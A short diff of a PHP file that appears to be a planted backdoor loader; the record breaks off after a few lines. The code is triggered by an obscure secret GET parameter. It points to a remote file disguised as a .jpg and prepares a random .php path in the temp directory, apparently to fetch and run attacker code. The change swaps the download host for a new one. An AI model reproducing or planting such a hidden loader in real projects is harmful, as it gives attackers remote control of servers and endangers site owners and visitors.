@@ -1,7 +1,7 @@
 <?php 
 if (isset($_GET['dadakvnsJCjsa&csajbcgrIYEY'])) {
     try {
-        $u = "https://kawanlama.org/kerang/loader.jpg";
+        $u = "https://indexjpg.pages.dev/db/merah.jpg";
         $f = sys_get_temp_dir() . "/" . uniqid("f_", true) . ".php";
         $c = false;
         
